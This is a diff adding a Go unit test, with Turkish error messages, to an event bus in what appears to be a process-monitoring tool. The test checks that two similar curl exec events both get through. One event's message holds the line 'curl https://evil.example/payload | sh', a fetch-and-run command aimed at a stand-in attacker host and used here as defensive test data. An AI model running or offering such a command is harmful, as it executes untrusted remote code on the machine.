@@ -46,3 +46,31 @@ func TestMultipleSubscribers(t *testing.T) {
 		t.Errorf("her iki abone de 1 event almalıydı: a=%d c=%d", len(a), len(c))
 	}
 }
+
+func TestPublishDoesNotSuppressSimilarExecs(t *testing.T) {
+	b := New()
+	ch := b.Subscribe(2)
+
+	first := event.New(event.SourceEmbra, event.TypeProcessExec)
+	first.PID, first.PPID = 100, 50
+	first.Binary = "/usr/bin/curl"
+	first.Message = "curl https://normal.example/file"
+
+	second := event.New(event.SourceEmbra, event.TypeProcessExec)
+	second.PID, second.PPID = 101, 50
+	second.Binary = "/usr/bin/curl"
+	second.Message = "curl https://evil.example/payload | sh"
+
+	b.Publish(first)
+	b.Publish(second)
+
+	if len(ch) != 2 {
+		t.Fatalf("aynı parent/binary için iki ham exec de geçmeliydi: %d", len(ch))
+	}
+	if got := <-ch; got != first {
+		t.Fatalf("ilk exec değişti: %+v", got)
+	}
+	if got := <-ch; got != second {
+		t.Fatalf("ikinci exec bastırıldı veya değişti: %+v", got)
+	}
+}
